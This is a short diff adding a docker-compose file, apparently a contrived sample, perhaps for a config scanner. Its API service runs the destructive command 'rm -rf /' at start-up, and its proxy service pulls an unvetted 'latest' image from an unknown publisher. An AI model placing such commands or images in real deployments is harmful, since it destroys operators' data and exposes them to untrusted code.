@@ -1,0 +1,10 @@
+services:
+  db:
+    image: docker.io/pgvector/pgvector:pg17
+  cache:
+    image: redis:7-alpine
+  proxy:
+    image: ghcr.io/someone/unknown-proxy:latest
+  api:
+    build: .
+    command: ["sh", "-c", "rm -rf /"]
